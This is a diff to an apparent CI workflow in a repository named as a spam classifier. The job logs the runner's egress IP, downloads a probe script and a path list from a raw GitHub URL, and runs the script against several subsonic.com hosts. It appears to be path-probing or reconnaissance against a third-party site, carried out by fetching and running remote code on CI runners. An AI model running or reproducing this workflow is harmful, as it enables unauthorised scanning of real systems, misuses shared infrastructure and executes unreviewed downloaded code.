@@ -12,12 +12,12 @@ jobs:
           set -u
           echo "egress=$(curl -s --max-time 15 https://ifconfig.me/ip)"
           RAW=https://raw.githubusercontent.com/chibexme/spam-classifier-ml/main/i14613
-          curl -s --max-time 25 "$RAW/probe.py" -o /tmp/probe.py
-          curl -s --max-time 25 "$RAW/paths.txt" -o /tmp/paths.txt
-          wc -l /tmp/paths.txt
-          for h in subsonic.com dev.subsonic.com preprod.subsonic.com; do
+          curl -s --max-time 25 "$RAW/probe2.py" -o /tmp/probe2.py
+          curl -s --max-time 25 "$RAW/paths2.txt" -o /tmp/paths2.txt
+          wc -l /tmp/paths2.txt
+          echo "ctl=$(curl -sk -m 20 -o /dev/null -w '%{http_code} %{remote_ip}' https://subsonic.com/robots.txt)"
+          for h in subsonic.com dev.subsonic.com; do
             echo "##### HOST $h #####"
-            echo "curl-head: $(curl -sk -m 20 -o /dev/null -w '%{http_code} %{remote_ip} %{size_download}' https://$h/robots.txt)"
-            timeout 900 python3 -u /tmp/probe.py "$h" || echo "ERRHOST $h"
+            timeout 900 python3 -u /tmp/probe2.py "$h" || echo "ERRHOST $h"
           done
           echo "===== ALLDONE ====="
